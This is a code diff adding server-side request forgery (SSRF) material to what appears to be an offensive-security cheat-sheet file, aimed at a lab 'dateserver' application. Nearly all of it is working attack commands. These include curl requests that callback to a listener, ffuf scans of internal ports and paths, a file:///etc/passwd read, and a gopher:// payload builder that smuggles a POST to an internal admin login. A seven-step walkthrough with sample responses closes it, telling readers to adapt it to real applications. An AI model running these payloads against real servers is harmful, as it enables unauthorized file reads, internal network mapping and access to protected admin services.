@@ -1355,19 +1355,243 @@ C:\\inetpub\\wwwroot\\web.config
   // =========================================================
 
   ssrf = `
-# Test server-side URL parameters:
-
+# Look for parameters or features that cause the server to fetch a URL.
 ?url=
 ?uri=
 ?path=
 ?dest=
 ?redirect=
 ?link=
+dateserver=
 
-Example:
+# Send a URL pointing to a listener you control, reachable from the server.
+nc -lnvp <LPORT>
+curl -s -X POST http://<IP>:<PORT>/index.php \\
+  --data-urlencode 'dateserver=http://<LHOST>:<LPORT>/ssrf-check' \\
+  --data-urlencode 'date=2024-01-01'
 
-http://127.0.0.1
-http://localhost
+# A received HTTP request confirms that the server made an outbound request.
+# Next, request a known page on the server:
+curl -s -X POST http://<IP>:<PORT>/index.php \\
+  --data-urlencode 'dateserver=http://127.0.0.1/index.php' \\
+  --data-urlencode 'date=2024-01-01'
+# If its contents are returned, the SSRF is non-blind. Otherwise it may be blind.
+# Adapt the endpoint, parameter names and addresses to the application.
+  `;
+
+ssrfRawExamples = `
+# Raw HTTP comparison for an intentionally vulnerable, isolated lab only.
+# Example application: POST /preview with a form field named "target".
+# Configure app.lab.test, assets.lab.test and the loopback /health service in your lab.
+
+# Baseline: fetch a controlled service expected by the feature.
+POST /preview HTTP/1.1
+Host: app.lab.test
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 36
+Connection: close
+
+target=http://assets.lab.test/health
+
+# Lab-only comparison: the same field points to a harmless loopback health endpoint.
+POST /preview HTTP/1.1
+Host: app.lab.test
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 30
+Connection: close
+
+target=http://127.0.0.1/health
+
+# A different response or a lab service log can confirm server-side fetching.
+# Do not substitute admin, credential, metadata, or other sensitive endpoints.
+`;
+
+  ssrfEnumeration = `
+# Compare responses for a known HTTP service and a likely closed local port.
+# In this example, the application reports "Failed to connect to" for failures.
+seq 1 10000 > ports.txt
+ffuf -w ports.txt -u http://<IP>:<PORT>/index.php -X POST \\
+  -H 'Content-Type: application/x-www-form-urlencoded' \\
+  -d 'dateserver=http://127.0.0.1:FUZZ/&date=2024-01-01' \\
+  -fr 'Failed to connect to'
+
+# Results are candidates, not proof: other errors can evade the filter.
+# Non-HTTP services may cause different errors even when their port is open.
+# Check response bodies and repeat individual probes before drawing conclusions.
+
+# Enumerate paths on an internal virtual host; establish its 404/403 baseline first.
+ffuf -w /opt/SecLists/Discovery/Web-Content/raft-small-words.txt \\
+  -u http://<IP>:<PORT>/index.php -X POST \\
+  -H 'Content-Type: application/x-www-form-urlencoded' \\
+  -d 'dateserver=http://dateserver.htb/FUZZ.php&date=2024-01-01' \\
+  -fr 'Server at dateserver.htb Port 80'
+# The filter is specific to this lab's error pages; adjust it to the target.
+# The outer HTTP status may be 200 even when the internal request returned 404.
+  `;
+
+  ssrfFileAccess = `
+# If the server's URL fetcher supports file://, test a known readable file.
+curl -s -X POST http://<IP>:<PORT>/index.php \\
+  --data-urlencode 'dateserver=file:///etc/passwd' \\
+  --data-urlencode 'date=2024-01-01'
+
+# A reflected file confirms file access through the URL fetcher.
+# Access depends on supported schemes and the application process permissions.
+  `;
+
+  ssrfGopher = `
+# If the fetcher supports gopher://, it may send chosen bytes to an internal TCP service.
+# Example: build an HTTP POST for an authorized lab's internal login endpoint.
+# The request body length is calculated in bytes and HTTP lines end with CRLF.
+PAYLOAD=$(python3 -c 'from urllib.parse import quote; body = b"adminpw=example"; req = b"POST /admin.php HTTP/1.1\\r\\nHost: dateserver.htb\\r\\nContent-Type: application/x-www-form-urlencoded\\r\\nContent-Length: " + str(len(body)).encode() + b"\\r\\nConnection: close\\r\\n\\r\\n" + body; print("gopher://dateserver.htb:80/_" + quote(req, safe=""))')
+curl -s -X POST http://<IP>:<PORT>/index.php \\
+  --data-urlencode "dateserver=$PAYLOAD" \\
+  --data-urlencode 'date=2024-01-01'
+
+# quote() encodes the gopher payload; --data-urlencode adds the form-encoding layer.
+# Support for gopher and the ability to reach the service depend on the fetcher.
+# Gopherus can generate payloads for services such as SMTP, Redis and MySQL:
+python2.7 gopherus.py --exploit smtp
+# The original Gopherus requires Python 2; review and run legacy tools in isolation.
+  `;
+
+  ssrfBlind = `
+# Blind SSRF does not return the fetched response to the user.
+# Confirm the outbound request with a controlled HTTP or DNS listener.
+# A callback proves a request was made, not that its response is visible.
+
+# Compare application behavior for known open and closed local services.
+# Different messages or timing can provide an indirect signal for enumeration.
+# In some applications, only valid HTTP responses produce a distinct result:
+# a non-HTTP service can be open but still look like a connection failure.
+
+# If file:// is supported, compare a known existing and a nonexistent file:
+file:///etc/passwd
+file:///this-file-should-not-exist-ssrf-test
+# A difference may reveal file existence, not necessarily file contents.
+# Uniform responses do not rule out blind interactions or out-of-band effects.
+  `;
+
+  ssrfFullWalkthrough = `
+# =========================================================
+# FULL SSRF WALKTHROUGH - from discovery to internal access
+# Target (lab example): http://<IP>:<PORT>/index.php
+# Only test targets you are authorized to assess.
+# =========================================================
+
+# ---------------------------------------------------------
+# STEP 1 - Baseline request with curl
+# Learn the normal behavior of the "dateserver" feature before touching it.
+# ---------------------------------------------------------
+curl -s -i -X POST http://<IP>:<PORT>/index.php \\
+  --data-urlencode 'dateserver=http://dateserver.htb/index.php' \\
+  --data-urlencode 'date=2024-01-01'
+
+# ---------------------------------------------------------
+# STEP 2 - Same request, raw HTTP (Burp Suite Repeater view)
+# Send the request through Burp's proxy (127.0.0.1:8080) once with curl -x,
+# then edit/replay it directly in Repeater using this raw format.
+# ---------------------------------------------------------
+curl -s -i -x http://127.0.0.1:8080 -X POST http://<IP>:<PORT>/index.php \\
+  --data-urlencode 'dateserver=http://dateserver.htb/index.php' \\
+  --data-urlencode 'date=2024-01-01'
+
+# --- Repeater: request tab ---
+# POST /index.php HTTP/1.1
+# Host: <IP>:<PORT>
+# Content-Type: application/x-www-form-urlencoded
+# Content-Length: 76
+#
+# dateserver=http%3A%2F%2Fdateserver.htb%2Findex.php&date=2024-01-01
+
+# --- Repeater: response tab (baseline) ---
+# HTTP/1.1 200 OK
+# Content-Type: text/html; charset=UTF-8
+#
+# <html><body>Server at dateserver.htb Port 80</body></html>
+
+# ---------------------------------------------------------
+# STEP 3 - Prove outbound requests with a controlled listener
+# Confirms the server itself makes the request (first sign of SSRF).
+# ---------------------------------------------------------
+nc -lnvp <LPORT>
+
+curl -s -X POST http://<IP>:<PORT>/index.php \\
+  --data-urlencode 'dateserver=http://<LHOST>:<LPORT>/ssrf-check' \\
+  --data-urlencode 'date=2024-01-01'
+# A GET /ssrf-check on your nc listener confirms the callback.
+
+# ---------------------------------------------------------
+# STEP 4 - Pivot to an internal/loopback target
+# In Repeater, change only the "dateserver" parameter and resend.
+# ---------------------------------------------------------
+curl -s -i -X POST http://<IP>:<PORT>/index.php \\
+  --data-urlencode 'dateserver=http://127.0.0.1/index.php' \\
+  --data-urlencode 'date=2024-01-01'
+
+# --- Repeater: request tab (modified parameter) ---
+# POST /index.php HTTP/1.1
+# Host: <IP>:<PORT>
+# Content-Type: application/x-www-form-urlencoded
+# Content-Length: 58
+#
+# dateserver=http%3A%2F%2F127.0.0.1%2Findex.php&date=2024-01-01
+
+# --- Repeater: response tab (non-blind SSRF confirmed) ---
+# HTTP/1.1 200 OK
+# Content-Type: text/html; charset=UTF-8
+#
+# <html><body>Internal admin panel - restricted</body></html>
+# The reflected internal content confirms the SSRF is non-blind.
+
+# ---------------------------------------------------------
+# STEP 5 - Enumerate internal ports (Burp Intruder / ffuf)
+# Intruder: mark the port as a payload position, e.g.
+#   dateserver=http://127.0.0.1:§8080§/&date=2024-01-01
+# Load a numeric payload list (1-65535 or a common-ports list) and filter
+# results by response length/status to spot open ports.
+# ---------------------------------------------------------
+seq 1 10000 > ports.txt
+ffuf -w ports.txt -u http://<IP>:<PORT>/index.php -X POST \\
+  -H 'Content-Type: application/x-www-form-urlencoded' \\
+  -d 'dateserver=http://127.0.0.1:FUZZ/&date=2024-01-01' \\
+  -fr 'Failed to connect to'
+
+# ---------------------------------------------------------
+# STEP 6 - Access an internal file (if file:// is supported)
+# ---------------------------------------------------------
+curl -s -i -X POST http://<IP>:<PORT>/index.php \\
+  --data-urlencode 'dateserver=file:///etc/passwd' \\
+  --data-urlencode 'date=2024-01-01'
+
+# --- Repeater: response tab ---
+# HTTP/1.1 200 OK
+# Content-Type: text/html; charset=UTF-8
+#
+# root:x:0:0:root:/root:/bin/bash
+# daemon:x:1:1:daemon:/usr/sbin:/usr/sbin/nologin
+# ...
+
+# ---------------------------------------------------------
+# STEP 7 - Escalate to an internal service with gopher://
+# Build a raw request to an internal admin login and smuggle it via gopher.
+# ---------------------------------------------------------
+PAYLOAD=$(python3 -c 'from urllib.parse import quote; body = b"adminpw=example"; req = b"POST /admin.php HTTP/1.1\\r\\nHost: dateserver.htb\\r\\nContent-Type: application/x-www-form-urlencoded\\r\\nContent-Length: " + str(len(body)).encode() + b"\\r\\nConnection: close\\r\\n\\r\\n" + body; print("gopher://dateserver.htb:80/_" + quote(req, safe=""))')
+curl -s -i -X POST http://<IP>:<PORT>/index.php \\
+  --data-urlencode "dateserver=$PAYLOAD" \\
+  --data-urlencode 'date=2024-01-01'
+
+# --- Repeater: response tab (internal POST executed via gopher) ---
+# HTTP/1.1 200 OK
+# Content-Type: text/html; charset=UTF-8
+#
+# <html><body>Welcome, admin.</body></html>
+
+# ---------------------------------------------------------
+# Summary of the chain:
+# baseline -> callback confirmation -> internal pivot -> port/path
+# enumeration -> file read -> internal service write via gopher.
+# Adapt endpoints, parameter names and payloads to the real application.
   `;
 
   // =========================================================
